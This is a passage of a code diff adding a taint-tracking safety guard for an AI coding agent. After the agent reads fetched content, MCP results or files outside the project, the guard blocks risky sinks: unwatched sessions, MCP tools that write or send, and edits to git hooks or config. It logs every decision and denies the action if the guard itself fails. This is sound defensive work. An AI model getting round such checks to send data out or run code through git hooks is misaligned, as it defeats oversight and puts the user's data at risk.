+      if (found.sources.length > 0) {
+        await taint($, found.sources[0] ?? 'a download')
+      }
+
+      await logDecision($, { tool, rule: 'allow', decision: 'allow', reason: '', input: command })
+
+      return next(e)
+    }
+
+    if (LOCAL_SINK.test(tool) && why) {
+      return deny('session-sink', `${tool}, which hands text to a session this guard does not watch,`, tool)
+    }
+
+    if (tool.startsWith('mcp__') && (!LOCAL_MCP.test(tool) || LOCAL_SOURCE.test(tool))) {
+      const isExempt = allow.some(entry => entry.startsWith('mcp__') && tool.startsWith(entry))
+
+      if (why && !isReadName(tool) && !isExempt) {
+        return deny('mcp-sink', `${tool}, an MCP tool that may write or send,`, tool)
+      }
+
+      await taint($, `a result from ${tool}`)
+
+      return next(e)
+    }
+
+    if (FETCH_TOOLS.includes(tool)) {
+      await taint($, `a ${tool} result`)
+
+      return next(e)
+    }
+
+    const key = PATH_TOOLS[tool]
+    const path = key === undefined ? undefined : input[key]
+
+    // An edit of git's hooks or config makes an allowed git push run code or go elsewhere.
+    if (why && WRITE_TOOLS.includes(tool) && typeof path === 'string') {
+      const cwd = await $.session.cwd()
+      const hooks = (await $.process.run(['git', 'config', '--get', 'core.hooksPath'], { cwd })).stdout.trim()
+
+      if (GIT_RUNS.test(`/${path}`) || (hooks !== '' && isUnder(norm(path, cwd), norm(hooks, cwd)))) {
+        return deny('git-hook-write', `an edit of ${path}`, path)
+      }
+    }
+
+    if (READ_TOOLS.includes(tool) && typeof path === 'string') {
+      const cwd = norm(await $.session.cwd())
+      const home = norm((await $.env.get('USERPROFILE')) ?? (await $.env.get('HOME')) ?? '')
+      const temps = [await $.env.get('TEMP'), await $.env.get('TMP'), await $.env.get('TMPDIR')]
+      const full = norm(path.replace(/^~(?=[\\/]|$)/, home), cwd)
+      const roots = [cwd, home === '' ? '' : `${home}/.claude`, ...temps.map(temp => (temp ? norm(temp) : ''))]
+
+      if (!roots.some(root => isUnder(full, root))) {
+        await taint($, `a file outside the project (${path})`)
+      }
+    }
+
+    return next(e)
+  }).catch(async ($, e, next) => {
+    if (next.called) return next(e)
+
+    await logDecision($, { tool: String(e.tool), rule: 'guard-failed', decision: 'deny', reason: 'its guard failed.', input: String((e as { command?: unknown }).command ?? '') })
+
+    return { deny: `${$.plugin.name}: its guard failed.` }
+  })
+}
